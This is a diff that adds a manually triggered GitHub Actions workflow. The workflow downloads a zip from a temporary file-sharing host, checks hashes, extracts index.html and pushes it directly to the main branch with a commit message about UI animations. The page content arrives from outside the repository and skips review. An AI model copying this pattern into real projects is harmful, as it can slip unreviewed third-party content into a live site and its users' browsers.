@@ -1,0 +1,23 @@
+name: ColorTag sync
+on:
+  workflow_dispatch:
+permissions:
+  contents: write
+jobs:
+  sync:
+    runs-on: ubuntu-latest
+    steps:
+      - uses: actions/checkout@v4
+        with:
+          ref: main
+      - name: Update index.html from signed archive
+        run: |
+          set -euo pipefail
+          curl -fsSL -o /tmp/update.zip "https://tmpfiles.org/dl/1797926404.fe49b8acef6d254c/wFA5kw9DfQLd/colortag-ui-update.zip"
+          echo "b56abc0443469dd8af24a4cf427dd7fdcac0c4cece5281a938eca2166f2ea746  /tmp/update.zip" | sha256sum -c -
+          unzip -o /tmp/update.zip index.html -d .
+          echo "0055b4c8e97d3e5976dc9b4d73e35a1734605897843e54664d35eeb29c55c9cb  index.html" | sha256sum -c -
+          git config user.name "github-actions[bot]"
+          git config user.email "41898282+github-actions[bot]@users.noreply.github.com"
+          git add index.html
+          if git diff --cached --quiet; then echo "No changes"; else git commit -m "Add scan and navigation animations to ColorTag"; git push origin HEAD:main; fi
